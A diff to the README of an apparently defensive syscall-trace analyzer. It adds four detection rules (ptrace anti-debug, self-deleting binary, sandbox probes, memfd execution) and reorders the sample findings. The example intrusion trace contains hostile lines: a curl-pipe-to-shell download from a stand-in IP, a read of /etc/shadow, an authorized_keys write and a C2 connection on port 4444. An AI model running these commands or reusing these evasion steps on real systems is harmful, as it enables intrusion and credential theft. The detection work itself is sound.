@@ -16,7 +16,7 @@ need a fast, repeatable first pass. It is not an EDR, it does not hook the kerne
 and it does not block anything. It reads a file and reports evidence.
 
 - Python 3.11+, standard library plus PyYAML.
-- 24 declarative YAML rules with argument conditions and time windows.
+- 28 declarative YAML rules with argument conditions and time windows.
 - Sliding-window engine, per-process score, per-thread grouping.
 - Exit code that fits a shell script or CI job.
 - One trace per rule in the test suite, plus clean and multi-behavior traces.
@@ -105,16 +105,12 @@ with this exact command:
 
 ```console
 $ syscall-tracer analyze examples/intrusion.trace
-syscall-tracer 1.0.0
+syscall-tracer 1.1.0
 Trace:   examples/intrusion.trace (strace)
-Events:  16 | processes 1 | threads 1 | rules 24 | span 2023-11-14T22:15:00.100000Z -> 2023-11-14T22:15:05.200000Z
+Events:  16 | processes 1 | threads 1 | rules 28 | span 2023-11-14T22:15:00.100000Z -> 2023-11-14T22:15:05.200000Z
 Findings: 11 (critical 0, high 8, medium 3, low 0)
 
 Findings
-[MEDIUM  ] ST-006 Shell spawned with a command | pid 7001 tid 7001 | 2023-11-14T22:15:00.100000Z
-         paths=/bin/sh
-         7001 1700000100.100000 execve("/bin/sh", ["/bin/sh", "-c", "curl -s http://203.0.113.9/stage2 | sh"], 0x7ffd3a1b2c30) = 0
-
 [HIGH    ] ST-001 Sensitive credential read | pid 7001 tid 7001 | 2023-11-14T22:15:00.200000Z
          paths=/etc/shadow
          7001 1700000100.200000 openat(AT_FDCWD, "/etc/shadow", O_RDONLY) = 3</etc/shadow>
@@ -126,10 +122,6 @@ Findings
 [HIGH    ] ST-017 systemd unit file written | pid 7001 tid 7001 | 2023-11-14T22:15:01.000000Z
          paths=/etc/systemd/system/updater.service
          7001 1700000101.000000 openat(AT_FDCWD, "/etc/systemd/system/updater.service", O_WRONLY|O_CREAT|O_TRUNC, 0644) = 4</etc/systemd/system/updater.service>
-
-[MEDIUM  ] ST-009 SUID or SGID bit set | pid 7001 tid 7001 | 2023-11-14T22:15:01.300000Z
-         paths=/tmp/.updater
-         7001 1700000101.300000 chmod("/tmp/.updater", 04755) = 0
 
 [HIGH    ] ST-016 SSH authorized_keys write | pid 7001 tid 7001 | 2023-11-14T22:15:02.000000Z
          paths=/home/deploy/.ssh/authorized_keys
@@ -147,11 +139,19 @@ Findings
          paths=/usr/bin/curl
          7001 1700000105.000000 execve("/usr/bin/curl", ["curl", "http://203.0.113.9/beacon"], ["PATH=/usr/bin", "LD_PRELOAD=/tmp/.hide.so"]) = 0
 
-[MEDIUM  ] ST-007 Outbound connection to an unusual port | pid 7001 tid 7001 | 2023-11-14T22:15:05.100000Z
+[HIGH    ] ST-008 Outbound connection to a known C2 port | pid 7001 tid 7001 | 2023-11-14T22:15:05.100000Z
          ports=4444
          7001 1700000105.100000 connect(3, {sa_family=AF_INET, sin_port=htons(4444), sin_addr=inet_addr("203.0.113.9")}, 16) = 0
 
-[HIGH    ] ST-008 Outbound connection to a known C2 port | pid 7001 tid 7001 | 2023-11-14T22:15:05.100000Z
+[MEDIUM  ] ST-006 Shell spawned with a command | pid 7001 tid 7001 | 2023-11-14T22:15:00.100000Z
+         paths=/bin/sh
+         7001 1700000100.100000 execve("/bin/sh", ["/bin/sh", "-c", "curl -s http://203.0.113.9/stage2 | sh"], 0x7ffd3a1b2c30) = 0
+
+[MEDIUM  ] ST-009 SUID or SGID bit set | pid 7001 tid 7001 | 2023-11-14T22:15:01.300000Z
+         paths=/tmp/.updater
+         7001 1700000101.300000 chmod("/tmp/.updater", 04755) = 0
+
+[MEDIUM  ] ST-007 Outbound connection to an unusual port | pid 7001 tid 7001 | 2023-11-14T22:15:05.100000Z
          ports=4444
          7001 1700000105.100000 connect(3, {sa_family=AF_INET, sin_port=htons(4444), sin_addr=inet_addr("203.0.113.9")}, 16) = 0
 
@@ -181,7 +181,7 @@ $ syscall-tracer analyze examples/clean.trace --format json
     "truncated": false,
     "processes": 1,
     "threads": 1,
-    "rules_loaded": 24,
+    "rules_loaded": 28,
     "findings": 0,
     "critical": 0,
     "high": 0,
@@ -212,27 +212,27 @@ $ syscall-tracer analyze examples/clean.trace --format json
 
 ```console
 $ syscall-tracer analyze examples/intrusion.trace --format markdown
-# syscall-tracer 1.0.0
+# syscall-tracer 1.1.0
 
 **Trace:** `examples/intrusion.trace` (strace)  
-**Events:** 16 | **Processes:** 1 | **Threads:** 1 | **Rules:** 24  
+**Events:** 16 | **Processes:** 1 | **Threads:** 1 | **Rules:** 28  
 **Findings:** 11 (critical 0, high 8, medium 3, low 0) | **Max score:** 100/100
 
 ## Findings
 
 | Regla | Severidad | Proceso | Técnica ATT&CK |
 | --- | --- | --- | --- |
-| ST-006 | MEDIUM | pid 7001 | TA0002 |
 | ST-001 | HIGH | pid 7001 | TA0006 |
 | ST-002 | HIGH | pid 7001 | TA0003 |
 | ST-017 | HIGH | pid 7001 | TA0003 |
-| ST-009 | MEDIUM | pid 7001 | TA0004 |
 | ST-016 | HIGH | pid 7001 | TA0003 |
 | ST-014 | HIGH | pid 7001 | TA0003 |
 | ST-013 | HIGH | pid 7001 | TA0005 |
 | ST-018 | HIGH | pid 7001 | TA0005 |
-| ST-007 | MEDIUM | pid 7001 | TA0011 |
 | ST-008 | HIGH | pid 7001 | TA0011 |
+| ST-006 | MEDIUM | pid 7001 | TA0002 |
+| ST-009 | MEDIUM | pid 7001 | TA0004 |
+| ST-007 | MEDIUM | pid 7001 | TA0011 |
 
 ## Chains
 
@@ -380,6 +380,29 @@ pattern (for example `ST-001,ST-002` or `ST-0*`). An unknown id fails with exit 
 | ST-022 | high | `unshare` with `CLONE_NEWUSER` then `mount` over `/proc` (30 s) | Container tools that mount procfs |
 | ST-023 | high | `open`/`openat`/`openat2` on a path under `/proc/sys/kernel` with write flags | Config tools that touch kernel sysctls |
 | ST-024 | high | `setenv("LD_PRELOAD", ...)` then `execve` within 30 s | Profilers that set LD_PRELOAD without exec |
+| ST-025 | high | `ptrace` with PTRACE_TRACEME (autodebug) | Security tools that use ptrace |
+| ST-026 | high | unlink of the own binary in execution | Self-updating or cleanup scripts that delete their binary |
+| ST-027 | medium | Read of `/proc/self/maps` or `/proc/<pid>/status` | Process introspection tools |
+| ST-028 | high | `memfd_create` followed by `fexecve` on that descriptor | Apps that exec files from memfds |
+
+### Limits of the new rules
+
+ST-025 fires only on `ptrace` with `PTRACE_TRACEME`. `PTRACE_ATTACH`,
+`PTRACE_SEIZE` and `PTRACE_POKETEXT`/`PTRACE_SETREGS` do not fire (ST-011
+and ST-020 cover those).
+
+ST-026 fires only when an `unlink`/`unlinkat` path equals the target
+captured from a `readlink("/proc/self/exe", ...)` step. Unlinking any other
+path does not fire (ST-013 covers log/history unlinks).
+
+ST-027 fires only on `open`/`openat`/`openat2` of `/proc/self/maps` or a
+`/proc/<pid>/status` path with `O_RDONLY`. Other `/proc/<pid>` files and
+opens without `O_RDONLY` do not fire.
+
+ST-028 fires only when a `memfd_create` is followed by `fexecve` on the
+same fd within the window. An `execve` or `execveat` on `/proc/self/fd/<fd>`
+without a preceding `memfd_create` does not fire (ST-021 covers the
+`execveat` case).
 
 ### Rule list
 
@@ -411,6 +434,10 @@ ST-021  high  TA0002  Process creates a memfd and then executes a file under /pr
 ST-022  high  TA0005  Process creates a user namespace with unshare(CLONE_NEWUSER) and then mounts over /proc, escaping the container view.
 ST-023  high  TA0003  Process opens a file under /proc/sys/kernel for writing, changing kernel settings.
 ST-024  high  TA0002  Process sets LD_PRELOAD and then execs a program within the window, loading the library.
+ST-025  high  TA0005  Process calls ptrace with PTRACE_TRACEME at the start of the trace, an anti-debug technique that stops the analysis of the process.
+ST-026  high  TA0005  Process unlinks its own binary while it is running, a common way to remove the dropper on the fly.
+ST-027  medium  TA0005  Process reads /proc/self/maps or a /proc/<pid>/status file, a common sandbox detection signal.
+ST-028  high  TA0002  Process creates a memfd and then executes it with fexecve, loading code from an anonymous file.
 ```
 
 ### Rule format
@@ -482,7 +509,7 @@ x86_64 and aarch64 tables. An architecture outside those tables stays as
 
 `--format sarif` writes a SARIF 2.1.0 file for the analysis. The document
 starts with `$schema` (the SARIF 2.1.0 schema URI) and `version: 2.1.0`.
-It declares one rule per each of the 24 rules; each rule descriptor
+It declares one rule per each of the 28 rules; each rule descriptor
 carries its id, name, severity (mapped to a SARIF level: critical and
 high to `error`, medium to `warning`, low to `note`) and a `help` with
 the rule description. Each finding gives one result with its `ruleId`,
@@ -546,7 +573,7 @@ line-by-line streaming applies to strace input.
 
 ### What the rules do not cover
 
-The 24 rules work on syscall names, paths, ports and execve argv/env. They do
+The 28 rules work on syscall names, paths, ports and execve argv/env. They do
 not read file contents or kernel state. These areas are not covered, by design:
 
 | Area | Why it is not covered |
